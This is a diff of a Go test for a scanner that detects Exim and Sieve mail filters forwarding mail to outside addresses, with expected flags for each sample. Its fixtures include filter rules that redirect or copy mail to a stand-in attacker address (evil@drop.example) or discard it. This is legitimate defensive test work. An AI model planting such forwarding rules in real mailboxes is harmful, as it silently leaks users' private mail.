@@ -21,22 +21,23 @@ func TestEximFilterFileKinds(t *testing.T) {
 		into     = "require [\"copy\",\"fileinto\"];\nredirect :copy \"evil@drop.example\";\n"
 	)
 	for content, want := range map[string]string{
-		"# Exim filter" + deliver:                                    "email_filter_exfil kept",
-		"\n\t #EXIM \tFilter-x" + deliver:                            "email_filter_exfil kept",
-		"# Sieve filter\n" + redirect:                                "email_filter_exfil kept",
-		"#sieveFILTER\n" + redirect:                                  "email_filter_exfil kept",
-		"\n\n \t#\tSieve \t filter-x\n" + redirect:                   "email_filter_exfil kept",
-		"# Sieve filter\n" + into + "keep; discard;":                 "email_filter_exfil kept",
-		"# Sieve filter\n" + into + "fileinto \"/home/u/mail/x/\";":  "email_filter_exfil kept",
-		"# Sieve filter\n" + into + "fileinto :copy \"/tmp/x\";":     "email_filter_exfil kept",
-		"# Sieve filter\n" + into + "discard;":                       "email_filter_exfil",
-		"# Sieve filter\n" + into + "fileinto \"/dev/null\";":        "email_filter_exfil",
-		"# Sieve filter\n" + into + "fileinto \"/dev/../dev/null\";": "email_filter_exfil",
-		"# Sieve filter\n" + into + "fileinto \"$home/mail/INBOX\";": "email_filter_exfil",
-		"# Sieve filter\nrequire \"vacation\";\nvacation \"away\";":  "",
-		"# Sieve filter\n":                                           "",
-		"evil@drop.example\n":                                        "email_filter_exfil",
-		"# list\n\nbob@example.com, \"a,b\"@drop.example\n":          "email_filter_exfil kept",
+		"# Exim filter" + deliver:                                                 "email_filter_exfil kept",
+		"\n\t #EXIM \tFilter-x" + deliver:                                         "email_filter_exfil kept",
+		"# Sieve filter\n" + redirect:                                             "email_filter_exfil kept",
+		"#sieveFILTER\n" + redirect:                                               "email_filter_exfil kept",
+		"\n\n \t#\tSieve \t filter-x\n" + redirect:                                "email_filter_exfil kept",
+		"# Sieve filter\n" + into + "keep; discard;":                              "email_filter_exfil kept",
+		"# Sieve filter\n" + into + "fileinto \"/home/u/mail/x/\";":               "email_filter_exfil",
+		"# Sieve filter\n" + into + "fileinto \"/home/u/mail/example.com/bob/\";": "email_filter_exfil kept",
+		"# Sieve filter\n" + into + "fileinto :copy \"/tmp/x\";":                  "email_filter_exfil kept",
+		"# Sieve filter\n" + into + "discard;":                                    "email_filter_exfil",
+		"# Sieve filter\n" + into + "fileinto \"/dev/null\";":                     "email_filter_exfil",
+		"# Sieve filter\n" + into + "fileinto \"/dev/../dev/null\";":              "email_filter_exfil",
+		"# Sieve filter\n" + into + "fileinto \"$home/mail/INBOX\";":              "email_filter_exfil",
+		"# Sieve filter\nrequire \"vacation\";\nvacation \"away\";":               "",
+		"# Sieve filter\n":    "",
+		"evil@drop.example\n": "email_filter_exfil",
+		"# list\n\nbob@example.com, \"a,b\"@drop.example\n": "email_filter_exfil kept",
 		// Exim can join an open quote, comment or backslash with the next lines,
 		// so nothing after it is proof of a copy, or of a local address.
 		"x@example.com (\nevil@drop.example\n":                             "email_filter_exfil",
@@ -71,7 +72,7 @@ func TestEximFilterFileKinds(t *testing.T) {
 			t.Fatal(err)
 		}
 		got := ""
-		for _, f := range scoreFilterRules(rules, filterMailbox{localPart: "bob", domain: "example.com"}, map[string]bool{"example.com": true}, nil) {
+		for _, f := range scoreFilterRules(rules, filterMailbox{localPart: "bob", domain: "example.com", home: "/home/u"}, map[string]bool{"example.com": true}, nil) {
 			got += f.check
 			if f.retainsLocalCopy {
 				got += " kept"
